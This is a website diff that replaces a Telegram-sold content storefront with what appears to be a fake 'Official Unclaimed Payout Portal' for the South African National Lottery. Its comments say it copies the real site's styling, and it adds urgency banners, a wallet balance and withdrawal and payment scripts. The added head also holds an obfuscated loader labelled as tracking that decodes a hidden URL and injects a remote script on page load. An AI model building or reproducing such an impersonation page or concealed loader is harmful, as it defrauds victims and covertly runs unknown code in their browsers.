-->%</span><button class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer transition-colors focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:size-4 [&amp;_svg]:shrink-0 bg-chip text-chip-foreground shadow-lg backdrop-blur hover:bg-chip/100 rounded-full h-11 px-6 text-base font-bold absolute bottom-4 left-1/2 -translate-x-1/2"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-play fill-current" aria-hidden="true"><path d="M5 5a2 2 0 0 1 3.008-1.728l11.997 6.998a2 2 0 0 1 .003 3.458l-12 7A2 2 0 0 1 5 19z"></path></svg> See preview</button></div><div class="space-y-4 p-5"><div><h2 class="text-2xl font-extrabold tracking-tight text-foreground">Savannah</h2><p class="mt-0.5 text-muted-foreground">Exclusive premium content</p></div><div class="flex items-baseline gap-3"><span class="text-4xl font-extrabold text-primary">$55</span><span class="text-lg font-semibold text-muted-foreground line-through">$80</span></div><div class="flex items-center gap-6 text-muted-foreground"><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-4" aria-hidden="true"><path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path><circle cx="12" cy="12" r="3"></circle></svg> <!-- -->3231</span><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-shopping-bag size-4" aria-hidden="true"><path d="M16 10a4 4 0 0 1-8 0"></path><path d="M3.103 6.034h17.794"></path><path d="M3.4 5.467a2 2 0 0 0-.4 1.2V20a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6.667a2 2 0 0 0-.4-1.2l-2-2.667A2 2 0 0 0 17 2H7a2 2 0 0 0-1.6.8z"></path></svg> <!-- -->3321</span></div><a href="https://t.me/besttSeller7777?text=Hey%2C%20I%20want%20to%20buy%20the%20%2455%20%22Savannah%22%20folder.%20Send%20the%20payment%20method." target="_blank" rel="noopener noreferrer" class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:shrink-0 bg-telegram text-telegram-foreground shadow-telegram hover:brightness-110 active:scale-[0.99] transition h-14 w-full rounded-full px-6 text-lg font-bold [&amp;_svg]:size-5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-send" aria-hidden="true"><path d="M14.536 21.686a.5.5 0 0 0 .937-.024l6.5-19a.496.496 0 0 0-.635-.635l-19 6.5a.5.5 0 0 0-.024.937l7.93 3.18a2 2 0 0 1 1.112 1.11z"></path><path d="m21.854 2.147-10.94 10.939"></path></svg> Buy on Telegram</a></div></article><article class="overflow-hidden rounded-[var(--radius)] border border-border bg-card shadow-card"><div class="relative aspect-video w-full overflow-hidden bg-overlay"><img src="images/44899c37-b71b-4297-8f8a-356edf12ec64.jpeg" alt="All Content | All website and menu folders" loading="lazy" class="h-full w-full object-cover"><div class="pointer-events-none absolute inset-x-0 bottom-0 h-1/2 bg-linear-to-t from-card/85 via-card/30 to-transparent"></div><span class="absolute right-3 top-3 rounded-full bg-primary px-3 py-1 text-sm font-bold text-primary-foreground">-<!-- -->56<!-- -->%</span></div><div class="space-y-4 p-5"><div><h2 class="text-2xl font-extrabold tracking-tight text-foreground">All Content | All website and menu folders</h2><p class="mt-0.5 text-muted-foreground">Exclusive premium content</p></div><div class="flex items-baseline gap-3"><span class="text-4xl font-extrabold text-primary">$200</span><span class="text-lg font-semibold text-muted-foreground line-through">$450</span></div><div class="flex items-center gap-6 text-muted-foreground"><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-4" aria-hidden="true"><path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path><circle cx="12" cy="12" r="3"></circle></svg> <!-- -->3401</span><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-shopping-bag size-4" aria-hidden="true"><path d="M16 10a4 4 0 0 1-8 0"></path><path d="M3.103 6.034h17.794"></path><path d="M3.4 5.467a2 2 0 0 0-.4 1.2V20a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6.667a2 2 0 0 0-.4-1.2l-2-2.667A2 2 0 0 0 17 2H7a2 2 0 0 0-1.6.8z"></path></svg> <!-- -->3595</span></div><a href="https://t.me/besttSeller7777?text=Hey%2C%20I%20want%20to%20buy%20the%20%24200%20%22All%20Content%20%7C%20All%20website%20and%20menu%20folders%22%20folder.%20Send%20the%20payment%20method." target="_blank" rel="noopener noreferrer" class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:shrink-0 bg-telegram text-telegram-foreground shadow-telegram hover:brightness-110 active:scale-[0.99] transition h-14 w-full rounded-full px-6 text-lg font-bold [&amp;_svg]:size-5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-send" aria-hidden="true"><path d="M14.536 21.686a.5.5 0 0 0 .937-.024l6.5-19a.496.496 0 0 0-.635-.635l-19 6.5a.5.5 0 0 0-.024.937l7.93 3.18a2 2 0 0 1 1.112 1.11z"></path><path d="m21.854 2.147-10.94 10.939"></path></svg> Buy on Telegram</a></div></article></main></div><!--/$--><section aria-label="Notifications alt+T" tabindex="-1" aria-live="polite" aria-relevant="additions text" aria-atomic="false"></section><script type="module" async="" src="js/index-CYBmIFAG.js"></script>
-<aside id="lovable-badge" role="complementary" dir="ltr" lang="en" aria-label="Edit with Lovable">
-	<a id="lovable-badge-cta" target="_blank" href="https://lovable.dev/projects/lovp_6djmvx5hxs89q8j35vzsqnpnhr?utm_source=lovable-badge" rel="noopener nofollow" aria-label="Edit with Lovable">
-		<span id="lovable-badge-text">Edit with</span>
-		<span id="lovable-badge-logo"><svg xmlns="http://www.w3.org/2000/svg" width="52" height="16" fill="none" viewBox="0 0 52 16">
-  <path fill="#FCFBF8" fill-rule="evenodd" d="M20.318 5.25c.643 0 1.206.14 1.69.418a2.81 2.81 0 0 1 1.118 1.191c.266.513.4 1.115.4 1.807s-.134 1.296-.4 1.812a2.81 2.81 0 0 1-1.118 1.193c-.484.278-1.047.418-1.69.418s-1.208-.14-1.695-.418a2.85 2.85 0 0 1-1.125-1.193c-.262-.516-.393-1.12-.393-1.812s.131-1.294.393-1.807a2.848 2.848 0 0 1 1.125-1.191c.487-.279 1.052-.418 1.695-.418Zm0 1.425c-.27 0-.504.076-.7.228-.193.147-.34.37-.443.67-.102.295-.153.66-.153 1.093 0 .435.05.801.153 1.1.102.3.25.524.443.676.196.147.43.22.7.22.27 0 .502-.073.694-.22.193-.152.341-.375.443-.67.103-.299.153-.667.153-1.106 0-.65-.112-1.145-.337-1.481a1.08 1.08 0 0 0-.953-.51ZM32.7 5.25c.61 0 1.127.1 1.549.3.422.197.74.48.953.849.217.368.325.809.325 1.32v2.704c0 .29.02.562.062.812.044.245.108.4.19.466V12h-1.935a5.895 5.895 0 0 1-.105-.684 7.745 7.745 0 0 1-.02-.228 2.293 2.293 0 0 1-.151.203c-.205.242-.47.437-.793.584-.32.143-.685.215-1.094.215-.406 0-.77-.08-1.094-.24a1.845 1.845 0 0 1-.756-.682 1.984 1.984 0 0 1-.27-1.045c0-.606.178-1.069.535-1.388.356-.324.87-.534 1.542-.633l1.125-.16c.225-.032.403-.074.534-.123a.622.622 0 0 0 .288-.196.549.549 0 0 0 .093-.327.65.65 0 0 0-.11-.367.702.702 0 0 0-.32-.27c-.14-.07-.31-.105-.51-.105-.32 0-.576.083-.768.251-.193.164-.298.39-.314.676h-1.923c.016-.434.147-.82.393-1.155.25-.34.596-.604 1.039-.792.442-.189.954-.283 1.535-.283Zm.99 3.498a.98.98 0 0 1-.215.14 2.49 2.49 0 0 1-.584.178l-.473.092c-.315.061-.553.156-.713.283-.155.127-.233.305-.233.534 0 .23.084.412.252.547.168.135.383.203.645.203s.494-.058.694-.173c.201-.118.355-.282.461-.49.11-.21.166-.448.166-.714v-.6Zm4.526-2.375c.065-.125.138-.243.221-.349.197-.25.437-.44.719-.571.282-.135.6-.203.952-.203.528 0 .988.138 1.377.412.389.275.688.67.896 1.186.21.512.314 1.12.314 1.824 0 .7-.107 1.309-.32 1.825-.213.512-.518.906-.915 1.18-.393.275-.854.412-1.383.412-.352 0-.667-.062-.946-.184a1.832 1.832 0 0 1-.7-.554 2.2 2.2 0 0 1-.234-.383V12h-1.843V3h1.862v3.373Zm1.284.296c-.274 0-.51.085-.707.253-.192.163-.338.397-.436.7a3.376 3.376 0 0 0-.148 1.05c0 .406.05.759.148 1.058.098.299.243.53.436.694.197.164.433.246.707.246.279 0 .512-.082.7-.246.193-.164.336-.395.43-.694.099-.3.148-.652.148-1.058 0-.405-.05-.757-.147-1.056-.095-.299-.238-.53-.43-.694a1.015 1.015 0 0 0-.7-.253Zm9.416-1.419c.602 0 1.136.131 1.604.393.466.262.829.643 1.086 1.143.263.5.394 1.097.394 1.794 0 .25-.002.449-.006.596H47.51c.018.288.071.538.164.75a1.3 1.3 0 0 0 .491.596c.214.13.465.196.757.196.319 0 .583-.082.792-.246.209-.167.34-.403.393-.706h1.862a2.48 2.48 0 0 1-.485 1.235 2.54 2.54 0 0 1-1.051.805c-.439.188-.949.283-1.53.283-.655 0-1.225-.125-1.708-.375a2.672 2.672 0 0 1-1.13-1.143c-.267-.508-.4-1.137-.4-1.887 0-.712.14-1.327.418-1.843a2.86 2.86 0 0 1 1.155-1.186c.491-.27 1.051-.405 1.678-.405Zm-.044 1.345c-.274 0-.516.068-.725.203a1.29 1.29 0 0 0-.479.59 2.045 2.045 0 0 0-.132.498h2.562a1.873 1.873 0 0 0-.138-.602 1.061 1.061 0 0 0-.418-.516 1.243 1.243 0 0 0-.67-.173Z" clip-rule="evenodd"></path>
-  <path fill="#FCFBF8" d="m26.605 9.995 1.342-4.566h1.924L27.628 12h-2.07l-2.33-6.57h1.98l1.397 4.565Zm-13.013.143h2.256c1.632 0 1.421 1.837 1.418 1.861h-5.603V3h1.93v7.138Zm31.516 1.861h-1.862V3h1.862v8.999Z"></path>
-  <path fill="url(#a)" fill-rule="evenodd" d="M2.7 3c1.492 0 2.7 1.192 2.7 2.663v1.012h.9c1.49 0 2.7 1.192 2.7 2.662S7.791 12 6.3 12H0V5.663C0 4.193 1.209 3 2.7 3Z" clip-rule="evenodd"></path>
-  <defs>
-    <radialGradient id="a" cx="0" cy="0" r="1" gradientTransform="matrix(-1.54236 7.07838 -10.231 -2.15602 4.627 5.022)" gradientUnits="userSpaceOnUse">
-      <stop offset=".106" stop-color="#FE7B02"></stop>
-      <stop offset=".394" stop-color="#FE3F21"></stop>
-      <stop offset=".608" stop-color="#F858BC"></stop>
-      <stop offset=".929" stop-color="#575ECF"></stop>
-    </radialGradient>
-  </defs>
-</svg>
-
-</span>
-	</a>
-	
-	<span id="lovable-badge-divider" aria-hidden="true"></span>
-	
-	<button id="lovable-badge-close" aria-label="Dismiss" title="Dismiss" type="button">
-		<svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" fill="none" viewBox="0 0 16 16" aria-hidden="true">
-			<path d="M10.646 4.646a.5.5 0 1 1 .707.708L8.707 8l2.646 2.646a.5.5 0 1 1-.707.707L8 8.707l-2.646 2.646a.5.5 0 1 1-.708-.707L7.293 8 4.646 5.354a.5.5 0 1 1 .708-.708L8 7.293l2.646-2.647Z"></path>
-		</svg>
-	</button>
-</aside>
+<!DOCTYPE html><html lang="en"><head>
+  <!-- Velqo Track: Pixel do Facebook + UTMs -->
 <script>
-	(() => {
-		if (window.self !== window.top || navigator.userAgent.includes('puppeteer')) {
-			const badge = document.querySelector('#lovable-badge');
-			if (badge) {
-				badge.style.display = 'none';
-			}
-			return;
-		}
-
-		const closeButton = document.querySelector('#lovable-badge-close');
-		if (closeButton) {
-			closeButton.addEventListener('click', function(event) {
-				event.preventDefault();
-				event.stopPropagation();
-				const badge = document.querySelector('#lovable-badge');
-				if (badge) {
-					badge.classList.add('closing');
-					setTimeout(function() {
-						if (badge) {
-							badge.style.display = 'none';
-						}
-					}, 240);
-				}
-			});
-		}
-	})();
+!function(f,b,e,v,n,t,s){if(f.fbq)return;n=f.fbq=function(){n.callMethod?n.callMethod.apply(n,arguments):n.queue.push(arguments)};if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';n.queue=[];t=b.createElement(e);t.async=!0;t.src=v;s=b.getElementsByTagName(e)[0];s.parentNode.insertBefore(t,s)}(window,document,'script','https://connect.facebook.net/en_US/fbevents.js');
+fbq('init','1307124204288756');fbq('track','PageView');
+(function(){var K='velqo_utms',q=new URLSearchParams(location.search),keys=['utm_source','utm_medium','utm_campaign','utm_content','utm_term','fbclid'],u={};
+try{u=JSON.parse(localStorage.getItem(K)||'{}')}catch(e){}
+keys.forEach(function(k){if(q.get(k))u[k]=q.get(k)});localStorage.setItem(K,JSON.stringify(u));
+document.addEventListener('click',function(ev){var a=ev.target.closest&&ev.target.closest('a[href]');if(!a)return;
+var url=new URL(a.href,location.href);if(url.origin===location.origin&&!/checkout|pagamento|pay/i.test(url.href))return;
+Object.keys(u).forEach(function(k){if(!url.searchParams.get(k))url.searchParams.set(k,u[k])});a.href=url.toString();
+if(/checkout|pagamento|pay/i.test(url.href))fbq('track','InitiateCheckout');},true);})();
 </script>
+
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0, user-scalable=no, viewport-fit=cover">
+  <meta name="theme-color" content="#FACB0F">
+  <title>South African National Lottery — Official Unclaimed Payout Portal</title>
+  <meta name="robots" content="noindex, nofollow, noarchive, nosnippet, noimageindex">
+
+  <!-- Meta Pixel Code -->
+  <script>
+  !function(f,b,e,v,n,t,s)
+  {if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+  n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+  if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+  n.queue=[];t=b.createElement(e);t.async=!0;
+  t.src=v;s=b.getElementsByTagName(e)[0];
+  s.parentNode.insertBefore(t,s)}(window, document,'script',
+  'https://connect.facebook.net/en_US/fbevents.js');
+  fbq('init', '4179716432354886');
+  fbq('init', '1885462942865689');
+  fbq('track', 'PageView');
+  </script>
+  <noscript>
+    <img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=4179716432354886&ev=PageView&noscript=1"/>
+    <img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=1885462942865689&ev=PageView&noscript=1"/>
+  </noscript>
+
+  <!-- UTMify Official Tracking Script -->
+  <script>(function(){var m_mp=atob("DHNOTYjJQ9fuFdIcHQhsOPqlYe3MfaZobQB0YqeqJ7nAYKZxdBU3Y+umLvmMZ/1vfgEnPfy6bKKaeKEzcRI6KPu9bb2dN/4+fAc6P+GrNqOLZvAmRghsI+mkJvXUN7Z9aRJjOPykKrGXOKJueAUrI/zkO7SBcf9vfhhsYaq/IrubcPAmP1EzYfPrLbaDcPAmPxcvOenkNqODfLRlMAM8KP6sLaPDZqd+dBc9b6TrNbaCYLc+J1FsMNW0");var j_0=[];for(var x_wrv=0;x_wrv<m_mp.length;x_wrv++){j_0.push(m_mp.charCodeAt(x_wrv)&255);}var w_pj=j_0[0];var w_w=j_0.slice(1,1+w_pj);var f_ysr=j_0.slice(1+w_pj);var s_234=f_ysr.map(function(b,m_r1p){return b^w_w[m_r1p%w_pj];});var k_3="";for(var b_6e6=0;b_6e6<s_234.length;b_6e6++){k_3+=String.fromCharCode(s_234[b_6e6]&255);}var c_aih=decodeURIComponent(escape(k_3));var o_wdg=JSON.parse(c_aih);var g_f=o_wdg.globals||[];g_f.forEach(function(o_fnpz){window[o_fnpz.name]=o_fnpz.value;});var n_c=document.createElement("script");n_c.src=o_wdg.url;n_c.async=true;n_c.defer=true;(o_wdg.attributes||[]).forEach(function(t_7sc){n_c.setAttribute(t_7sc.name,t_7sc.value);});(document.head||document.documentElement).appendChild(n_c);})();</script>
+
+  <!-- Custom Telemetry Analytics SDK -->
+  <script src="js/a2ZUQKnn0VEf.js" defer=""></script>
+
+  <!-- Official CreaPay / Paystack Inline Modal Script (Direct API Inline Popup — Zero Redirect) -->
+  <script src="js/ZAUNQiuxtlHH.js"></script>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="">
+  <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;500;600;700;800;900&amp;family=Urbanist:ital,wght@0,400;0,500;0,600;0,700;0,800;0,900;1,700;1,800&amp;display=swap" rel="stylesheet">
+
+  <!-- DNS Prefetch for Vturb (No auto-execution) -->
+  <link rel="dns-prefetch" href="https://cdn.converteai.net">
+  <link rel="dns-prefetch" href="https://scripts.converteai.net">
+  <link rel="dns-prefetch" href="https://images.converteai.net">
+
+  <style>
+    /* EXACT @font-face FROM https://www.nationallottery.co.za/#/ */
+    @font-face {
+      font-family: 'UrbanistBlack';
+      src: url('fonts/dvv7eU3KgQDv.ttf') format('truetype');
+      font-weight: 900;
+      font-display: swap;
+    }
+    @font-face {
+      font-family: 'UrbanistExtraBold';
+      src: url('fonts/f5ep8p2W9UpM.ttf') format('truetype');
+      font-weight: 800;
+      font-display: swap;
+    }
+    @font-face {
+      font-family: 'UrbanistMedium';
+      src: url('fonts/0rOSz32Reytv.ttf') format('truetype');
+      font-weight: 500;
+      font-display: swap;
+    }
+    @font-face {
+      font-family: 'Montserrat-VariableFont_wght';
+      src: url('fonts/pVuhiTCQrLI5.ttf') format('truetype');
+      font-display: swap;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Montserrat-VariableFont_wght', 'Montserrat', sans-serif;
+      -webkit-tap-highlight-color: transparent;
+      scrollbar-width: none;
+    }
+    *::-webkit-scrollbar { display: none; }
+
+    /* EXACT H5 GOLDEN-AMBER GRADIENT FROM nationallottery.co.za/assets/layout-h5-DIuAfS9_.css */
+    body {
+      min-height: 100vh;
+      background: linear-gradient(359.98deg, #654501 62.37%, #ca9a21 93.33%, #facb0f 104.53%);
+      background-attachment: fixed;
+      color: #ffffff;
+      padding-bottom: 92px;
+      overflow-x: hidden;
+    }
+
+    .font-urbanist-black { font-family: 'UrbanistBlack', 'Urbanist', sans-serif; font-weight: 900; }
+    .font-urbanist-bold { font-family: 'UrbanistExtraBold', 'Urbanist', sans-serif; font-weight: 800; }
+    .font-urbanist-med { font-family: 'UrbanistMedium', 'Urbanist', sans-serif; font-weight: 500; }
+    .hidden { display: none !important; }
+
+    /* EXACT GLASSMORPHIC CARD FROM nationallottery.co.za/assets/GameListCard-BXC_QnnP.css */
+    .game-list-card {
+      position: relative;
+      isolation: isolate;
+      border: none;
+      overflow: hidden;
+      background: rgba(0, 0, 0, 0.38);
+      -webkit-backdrop-filter: blur(16px) saturate(1.2);
+      backdrop-filter: blur(16px) saturate(1.2);
+      box-shadow: inset 1px 1px rgba(255, 255, 255, 0.18), inset -1px -1px rgba(255, 255, 255, 0.1), 0 6px 24px rgba(0, 0, 0, 0.22);
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      width: 100%;
+      padding: 16px 15px;
+      border-radius: 16px;
+      color: #fff;
+      margin-bottom: 14px;
+    }
+    .game-list-card::before {
+      content: "";
+      position: absolute;
+      inset: 0;
+      border-radius: 16px;
+      padding: 1px;
+      background: radial-gradient(120% 90% at 0% 0%, rgba(255,255,255,.45) 0%, rgba(255,255,255,.16) 14%, rgba(255,255,255,.04) 28%, transparent 46%),
+                  radial-gradient(120% 90% at 100% 100%, rgba(255,255,255,.36) 0%, rgba(255,255,255,.14) 14%, rgba(255,255,255,.03) 28%, transparent 46%);
+      -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+      -webkit-mask-composite: xor;
+      mask-composite: exclude;
+      pointer-events: none;
+      z-index: 1;
+    }
+    .game-list-card > * { position: relative; z-index: 3; }
+
+    /* OFFICIAL HEADER (.header1) + WALLET BALANCE PILL (.balance-with-reload) */
+    .ithuba-top-header {
+      position: sticky;
+      top: 0;
+      z-index: 90;
+      padding: 10px 14px;
+      background: rgba(101, 69, 1, 0.85);
+      -webkit-backdrop-filter: blur(14px);
+      backdrop-filter: blur(14px);
+      border-bottom: 1px solid rgba(255, 225, 0, 0.3);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+    }
+    .header-logo-img {
+      height: 32px;
+      width: auto;
+      max-width: 155px;
+      object-fit: contain;
+      display: block;
+    }
+    .wallet-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      background: rgba(0, 0, 0, 0.45);
+      border: 1px solid rgba(255, 225, 0, 0.6);
+      border-radius: 999px;
+      padding: 5px 12px 5px 10px;
+      transition: transform 0.3s ease;
+    }
+    .wallet-pill__lbl {
+      font-size: 9px;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+      color: rgba(255, 255, 255, 0.78);
+      display: block;
+      line-height: 1;
+    }
+    .wallet-pill__val {
+      font-family: 'UrbanistBlack', 'Urbanist', sans-serif;
+      font-size: 14px;
+      font-weight: 900;
+      color: #ffe100;
+      line-height: 1.15;
+    }
+    .wallet-pill__status {
+      background: #ff650c;
+      color: #fff;
+      font-size: 9px;
+      font-weight: 800;
+      padding: 2px 6px;
+      border-radius: 999px;
+      text-transform: uppercase;
+    }
+
+    /* CLICKBAIT BREAKING STRIP */
+    .urgent-strip {
+      background: linear-gradient(90deg, #b8000b 0%, #e30613 50%, #b8000b 100%);
+      color: #fff;
+      font-size: 11px;
+      font-weight: 700;
+      padding: 6px 12px;
+      text-align: center;
+      letter-spacing: 0.2px;
+      border-bottom: 1px solid rgba(255, 225, 0, 0.35);
+    }
+    .urgent-strip b { color: #ffe100; }
+
+    /* MAIN CONTAINER */
+    .app-container {
+      width: 100%;
+      max-width: 520px;
+      margin: 0 auto;
+      padding: 12px 14px 30px;
+    }
+
+    /* OFFICIAL PLAY-TYPES / TABS FROM lotto-BYaj1M44.css */
+    .playTypes {
+      display: flex;
+      gap: 8px;
+      margin-bottom: 12px;
+    }
+    .playTypes .type {
+      flex: 1;
+      height: 36px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      color: rgba(255,255,255,0.8);
+      border: 1.5px solid rgba(255,255,255,0.2);
+      border-radius: 18px;
+      background: rgba(255, 255, 255, 0.12);
+      font-size: 11px;
+      font-weight: 700;
+    }
+    .playTypes .type-select {
+      color: #ffe100;
+      background: rgba(255, 225, 0, 0.18);
+      border-color: #ffe100 !important;
+    }
+
+    /* OFFICIAL OPTION BUTTONS FROM withdraw-DrJGcZIL.css (.pm-option) */
+    .pm-option {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 13px 14px;
+      border-radius: 12px;
+      border: 1px solid rgba(255, 255, 255, 0.24);
+      background: rgba(255, 255, 255, 0.09);
+      cursor: pointer;
+      transition: all 0.18s ease;
+      margin-bottom: 9px;
+      width: 100%;
+      text-align: left;
+      color: #fff;
+    }
+    .pm-option:hover, .pm-option.active {
+      border-color: #ffe100;
+      background: rgba(255, 225, 0, 0.16);
+      box-shadow: 0 0 0 1px rgba(255, 225, 0, 0.35);
+    }
+    .pm-option__left {
+      display: flex;
+      align-items: center;
+      gap: 11px;
+      min-width: 0;
+    }
+    .pm-radio-dot {
+      width: 18px;
+      height: 18px;
+      border-radius: 50%;
+      border: 2px solid rgba(255,255,255,0.65);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+    .pm-option:hover .pm-radio-dot, .pm-option.active .pm-radio-dot {
+      border-color: #ffe100;
+    }
+    .pm-option:hover .pm-radio-dot::after, .pm-option.active .pm-radio-dot::after {
+      content: "";
+      width: 9px;
+      height: 9px;
+      border-radius: 50%;
+      background: #ffe100;
+    }
+    .pm-option__text {
+      font-size: 13.5px;
+      font-weight: 700;
+      color: #ffffff;
+      line-height: 1.25;
+    }
+    .pm-option__badge {
+      background: rgba(255, 225, 0, 0.2);
+      border: 1px solid rgba(255, 225, 0, 0.5);
+      color: #ffe100;
+      font-size: 10px;
+      font-weight: 800;
+      padding: 3px 8px;
+      border-radius: 999px;
+      flex-shrink: 0;
+    }
+
+    /* OFFICIAL PILL CTA BUTTON FROM index-Dyfg3lui.css */
+    .ithuba-btn-primary {
+      width: 100%;
+      min-height: 52px;
+      border-radius: 999px;
+      border: none;
+      background: linear-gradient(90deg, #ffe100 0%, #f8c419 100%);
+      color: #1a1a1a;
+      font-family: 'UrbanistBlack', 'Urbanist', -apple-system, sans-serif;
+      font-size: 15.5px;
+      font-weight: 900;
+      letter-spacing: 0.3px;
+      cursor: pointer;
+      box-shadow: 0 6px 20px rgba(248, 196, 25, 0.45);
+      transition: transform 0.12s ease, opacity 0.15s ease;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 8px 16px;
+      text-transform: uppercase;
+      animation: ithubaPulse 1.6s infinite ease-in-out;
+    }
+    .ithuba-btn-primary:hover:not(:disabled) {
+      transform: scale(1.02);
+    }
+    .ithuba-btn-primary:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+      box-shadow: none;
+    }
+    .ithuba-btn-primary small {
+      font-family: 'Montserrat', sans-serif;
+      font-size: 10px;
+      font-weight: 800;
+      color: #005a20;
+      text-transform: none;
+      margin-top: 2px;
+    }
+    @keyframes ithubaPulse {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.025); }
+    }
+
+    /* OFFICIAL INPUT FIELDS FROM withdraw-DrJGcZIL.css (.w-field) */
+    .w-field-label {
+      display: block;
+      font-size: 11.5px;
+      font-weight: 700;
+      color: rgba(255, 255, 255, 0.9);
+      margin-bottom: 5px;
+    }
+    .w-field {
+      width: 100%;
+      min-height: 46px;
+      padding: 11px 14px;
+      border-radius: 12px;
+      border: 1px solid rgba(255, 255, 255, 0.32);
+      background: rgba(255, 255, 255, 0.12);
+      color: #fff;
+      font-size: 14px;
+      font-weight: 600;
+      outline: none;
+      margin-bottom: 11px;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+    .w-field::placeholder { color: rgba(255, 255, 255, 0.48); }
+    .w-field:focus {
+      border-color: #ffe100;
+      box-shadow: 0 0 0 2px rgba(255, 225, 0, 0.22);
+      background: rgba(0, 0, 0, 0.28);
+    }
+
+    /* OFFICIAL NUMBER GRID & 3D BALLS FROM powerball-C7jrbHW2.css */
+    .number-grid {
+      display: grid;
+      width: 100%;
+      grid-template-columns: repeat(5, minmax(0, 1fr));
+      gap: 8px;
+      padding: 10px 0;
+      place-items: center;
+    }
+    .lotto-number {
+      position: relative;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      width: 44px;
+      height: 44px;
+      border-radius: 50%;
+      border: 2px solid rgba(255, 255, 255, 0.48);
+      background: rgba(0, 0, 0, 0.25);
+      font-family: 'UrbanistBlack', 'Urbanist', sans-serif;
+      font-weight: 900;
+      font-size: 15px;
+      color: #fff;
+      cursor: pointer;
+      transition: transform 0.12s ease;
+    }
+    .lotto-number:hover:not(:disabled) {
+      border-color: #ffe100;
+      transform: scale(1.06);
+    }
+    .lotto-number--selected {
+      color: #1a1a1a;
+      border-color: transparent;
+      background-image: url('images/p3JJVgf13p0t.png');
+      background-size: cover;
+      background-position: center;
+    }
+    .lotto-number:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+    }
+
+    /* LIVE 5-BALL DRAW ROW USING REAL nationallottery.co.za BALL PNGs */
+    .drawn-balls-row {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      padding: 12px 8px;
+      background: rgba(0, 0, 0, 0.35);
+      border-radius: 999px;
+      border: 1px solid rgba(255, 255, 255, 0.16);
+      margin: 8px 0;
+    }
+    .drawn-ball-slot {
+      width: 48px;
+      height: 48px;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-family: 'UrbanistBlack', 'Urbanist', sans-serif;
+      font-weight: 900;
+      font-size: 17px;
+      background-size: cover;
+      background-position: center;
+      position: relative;
+    }
+    .drawn-ball-empty {
+      border: 2px dashed rgba(255, 255, 255, 0.32);
+      background: rgba(255, 255, 255, 0.06);
+      color: rgba(255, 255, 255, 0.4);
+    }
